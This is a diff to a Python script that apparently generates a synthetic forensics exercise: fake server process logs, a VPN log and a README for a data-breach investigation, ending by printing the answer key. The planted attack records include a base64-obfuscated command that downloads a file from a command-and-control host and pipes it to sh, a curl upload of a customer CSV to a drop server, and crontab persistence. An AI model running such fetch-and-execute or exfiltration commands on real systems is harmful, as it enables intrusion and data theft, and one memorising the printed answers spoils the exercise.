@@ -55,7 +55,10 @@ save("vpn.log", "# Time of Madrid (UTC+1)\n" + "\n".join(x for _, x in sorted(ro
 hosts = [f"srv-{i:02d}" for i in range(1, 9)]; server = R.choice(hosts); ev = []
 def e(t, host, user, parent, program, command): ev.append(dict(time=iso(t), host=host, user=user, parent=parent, program=program, command=command))
 any_t = lambda: friday + timedelta(seconds=R.randint(0, 5 * 86400))
-for _ in range(400): e(any_t(), R.choice(hosts), R.choice(names), "/bin/bash", *R.choice([("/usr/bin/ls", "ls -la"), ("/usr/bin/vim", "vim notes.txt"), ("/usr/bin/grep", "grep ERROR app.log")]))
+for _ in range(400):
+    t, who = any_t(), R.choice(names)
+    if who == victim and timedelta(0) <= t - entry < timedelta(hours=1): who = looked   # that hour of the victim belongs to the attacker
+    e(t, R.choice(hosts), who, "/bin/bash", *R.choice([("/usr/bin/ls", "ls -la"), ("/usr/bin/vim", "vim notes.txt"), ("/usr/bin/grep", "grep ERROR app.log")]))
 for _ in range(120): e(any_t(), R.choice(hosts), "root", "/usr/sbin/cron", "/bin/sh", "sh -c /usr/local/bin/rotate.sh")
 for _ in range(14): e(any_t(), R.choice(hosts), it, "/bin/bash", "/bin/bash", f"bash -c 'base64 -d logo-{R.randint(1, 9)}.b64 > logo.png'")
 for d in range(5): e(friday + timedelta(days=d, hours=4), "srv-01", "backup", "/usr/sbin/cron", "/usr/bin/curl", "curl -T /srv/backup/night.tar https://backup.lantern.example/night.tar")
@@ -63,7 +66,7 @@ hidden = f"curl -s http://{home_c2}/orders -o /tmp/.fonts/helper"
 b64 = base64.b64encode((hidden + "\n").encode()).decode()
 e(entry + timedelta(minutes=6), server, victim, "/usr/sbin/sshd", "/bin/bash", "bash -l"); e(entry + timedelta(minutes=8), server, victim, "/bin/bash", "/usr/bin/id", "id")
 e(entry + timedelta(minutes=11), server, victim, "/bin/bash", "/bin/bash", f"bash -c 'echo {b64} | base64 -d | sh'")
-left = f"/srv/data/{R.choice(['customers', 'orders', 'suppliers'])}-{R.randint(2019, 2026)}.csv"
+left = f"/srv/data/{R.choice(['customers', 'orders', 'invoices'])}-{R.randint(2019, 2026)}.csv"
 e(entry + timedelta(minutes=25), server, victim, "/bin/bash", "/usr/bin/ls", "ls /srv/data"); e(entry + timedelta(minutes=31), server, victim, "/bin/bash", "/usr/bin/curl", f"curl -T {left} http://{drop}/in/")
 e(entry + timedelta(hours=20, minutes=5), server, victim, "/bin/bash", "/usr/bin/crontab", "crontab -e")
 ev.sort(key=lambda x: x["time"])
@@ -80,9 +83,10 @@ On Wednesday morning, a customer calls: a stranger has their data. This is all w
 
   mail/                  the emails that arrived on Friday
   proxy.log              the pages that people visited on Friday          UTC
-  vpn.log                who connected from outside                       time of Madrid
+  vpn.log                who connected from outside through the VPN,
+                         the private way into the office network          time of Madrid
   attack-process.jsonl   the programs started on the servers              UTC
-  normal-process.jsonl   the same, on a weekend without problems, to try your rule
+  normal-process.jsonl   the same records without the attack, to try your rule
   usb.img                a USB stick that the cleaner found in reception on Friday evening
 """)
 for a, b in dict(link=bad, victim=victim, utc=entry.strftime("%H:%M:%S"), server=server, order=home_c2, left=left).items(): print(f"{a}={b}")
